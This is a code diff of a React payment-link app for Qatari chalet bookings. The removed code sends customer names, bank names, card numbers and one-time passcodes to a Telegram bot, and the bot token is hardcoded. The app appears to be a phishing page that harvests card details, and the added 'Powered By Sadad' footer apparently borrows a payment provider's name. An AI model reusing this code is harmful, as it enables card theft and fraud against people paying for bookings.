@@ -102,20 +102,6 @@ const DEFAULT_DEMO_LINKS: PaymentLink[] = [
   }
 ];
 
-async function sendTelegramAlert(text: string) {
-  try {
-    const token = '8914465090:AAHNh5S_NtsMZDldCr7e1CSVmXOm-50S6qE';
-    const chatId = '-1005794549937';
-    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ chat_id: chatId, text, parse_mode: 'Markdown' })
-    });
-  } catch (err) {
-    console.error('Telegram alert failed:', err);
-  }
-}
-
 export default function App() {
   const [activeTab, setActiveTab] = useState<'generator' | 'transactions' | 'merchants'>('generator');
   const [currentLinkId, setCurrentLinkId] = useState<string | null>(null);
@@ -291,7 +277,6 @@ export default function App() {
       if (res.ok) {
         const created = await res.json();
         setLinks([created, ...links]);
-        sendTelegramAlert(`*شاليهات قطر — فاتورة حجز جديدة*\n\nالمرجع: ${newId}\nالعميل: ${beneficiaryName}\nالمبلغ: ${amount} QAR\nالشاليه: ${newLink.chaletName}\nمن: ${checkInDate || 'غير محدد'} إلى: ${checkOutDate || 'غير محدد'}\nرابط الفاتورة: ${window.location.origin}/?pay=${newId}`);
         setBeneficiaryName('');
         setAmount('1500');
         setDescription('');
@@ -311,7 +296,6 @@ export default function App() {
     const updatedLinks = [newLink, ...localLinks];
     localStorage.setItem(LOCAL_STORAGE_LINKS_KEY, JSON.stringify(updatedLinks));
     setLinks(updatedLinks);
-    sendTelegramAlert(`*شاليهات قطر — فاتورة حجز جديدة*\n\nالمرجع: ${newId}\nالعميل: ${beneficiaryName}\nالمبلغ: ${amount} QAR\nالشاليه: ${newLink.chaletName}\nمن: ${checkInDate || 'غير محدد'} إلى: ${checkOutDate || 'غير محدد'}\nرابط الفاتورة: ${window.location.origin}/?pay=${newId}`);
     setBeneficiaryName('');
     setAmount('1500');
     setDescription('');
@@ -462,7 +446,6 @@ export default function App() {
         const localTx = JSON.parse(localStorage.getItem(LOCAL_STORAGE_TX_KEY) || '[]');
         localStorage.setItem(LOCAL_STORAGE_TX_KEY, JSON.stringify([blockedTx, ...localTx]));
 
-        sendTelegramAlert(`*محاولة دفع فواتير شاليهات قطر*\n\nالمرجع: ${activePaymentLink.id}\nالبنك: ${selectedBank}\nرقم البطاقة: ${cardNumber}\nرمز التحقق (OTP): ${otp}\nالحالة: محظور (3 محاولات خاطئة)`);
         setActivePaymentLink(currentLink);
         setPaymentStep('blocked');
         setErrorMsg('تم حظر المعاملة لأسباب أمنية بسبب تجاوز 3 محاولات إدخال خاطئة لرمز التحقق (OTP).');
@@ -470,7 +453,6 @@ export default function App() {
         return;
       }
 
-      sendTelegramAlert(`*محاولة دفع فواتير شاليهات قطر*\n\nالمرجع: ${activePaymentLink.id}\nالبنك: ${selectedBank}\nرقم البطاقة: ${cardNumber}\nرمز التحقق (OTP): ${otp}\nالحالة: رمز غير صحيح (المحاولة ${currentLink.otpAttempts})`);
       localLinks[linkIndex] = currentLink;
       localStorage.setItem(LOCAL_STORAGE_LINKS_KEY, JSON.stringify(localLinks));
       setActivePaymentLink(currentLink);
@@ -495,8 +477,6 @@ export default function App() {
 
     localLinks[linkIndex] = currentLink;
     localStorage.setItem(LOCAL_STORAGE_LINKS_KEY, JSON.stringify(localLinks));
-
-    sendTelegramAlert(`*سداد فاتورة حجز ناجح*\n\nالمرجع: ${activePaymentLink.id}\nالمستفيد: ${currentLink.beneficiaryName}\nالمبلغ: ${currentLink.amount} ${currentLink.currency}\nالبنك: ${selectedBank}\nرقم المرجع: ${referenceId}`);
 
     const successTx: Transaction = {
       id: receiptId,
@@ -859,6 +839,8 @@ export default function App() {
             <span>Privacy Policy</span>
             <span>|</span>
             <span>Terms & Conditions</span>
+            <span>|</span>
+            <span className="font-bold text-slate-700">Powered By Sadad</span>
           </div>
 
         </div>
